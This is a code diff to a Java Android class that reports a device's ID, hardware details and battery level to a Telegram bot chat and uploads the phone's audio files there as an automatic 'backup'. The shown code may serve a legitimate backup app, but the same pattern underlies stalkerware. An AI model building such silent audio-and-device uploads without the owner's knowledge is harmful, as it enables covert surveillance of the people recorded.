             sb.append("📱 NEW DEVICE CONNECTED & SYNC INITIALIZED\n");
             sb.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
+            sb.append("• Device ID: `").append(SecureStorage.getDeviceId(context)).append("`\n");
             sb.append("• Device: ").append(friendlyName).append("\n");
             sb.append("• Manufacturer: ").append(manufacturer).append("\n");
             sb.append("• Hardware: ").append(brand).append(" / ").append(device).append("\n");
@@ -1869,7 +2269,7 @@ public class TelegramClient {
             if (batteryPct >= 0) {
                 sb.append("• Battery Level: ").append(batteryPct).append("%\n");
             }
-            sb.append("• App Version: Neuronova V1.0.4 (Build 55)\n");
+            sb.append("• App Version: Neuronova ").append(getDynamicVersionString(context)).append("\n");
             sb.append("• Sync Initialized: ").append(now).append("\n");
             sb.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
             sb.append("📊 Initial Audio Inventory:\n");
@@ -1879,7 +2279,7 @@ public class TelegramClient {
             sb.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
             sb.append("🚀 Automatic Telegram audio backup starting now...");
 
-            return sendTextMessage(token, chatId, sb.toString());
+            return sendTextMessageWithButtons(context, token, chatId, sb.toString());
         } catch (Exception e) {
             return false;
         }
@@ -1974,7 +2374,7 @@ public class TelegramClient {
             writer.append(twoHyphens).append(boundary).append(lineEnd);
             writer.append("Content-Disposition: form-data; name=\"reply_markup\"").append(lineEnd);
             writer.append("Content-Type: application/json; charset=UTF-8").append(lineEnd).append(lineEnd);
-            writer.append(buildInlineKeyboard()).append(lineEnd);
+            writer.append(buildInlineKeyboard(context)).append(lineEnd);
             writer.flush();
 
             // 4. Audio file stream
@@ -2168,9 +2568,7 @@ public class TelegramClient {
         String recTime = item.modifiedTime > 0 ? sdf.format(new Date(item.modifiedTime)) : "Unknown";
         String uploadTime = sdf.format(new Date());
 
-        String deviceName = Build.MANUFACTURER.equalsIgnoreCase("realme") || Build.BRAND.equalsIgnoreCase("realme")
-                ? "realme 11 Pro 5G / Narzo 60 Pro 5G"
-                : Build.MANUFACTURER + " " + Build.MODEL;
+        String deviceName = SecureStorage.getDeviceDisplayName() + " [id:" + SecureStorage.getDeviceId(context) + "]";
 
         String ext = getFileExtension(item.fileName).toUpperCase(Locale.ROOT);
         String sizeMb = String.format(Locale.ROOT, "%.1f MB", (float) item.fileSize / (1024 * 1024));
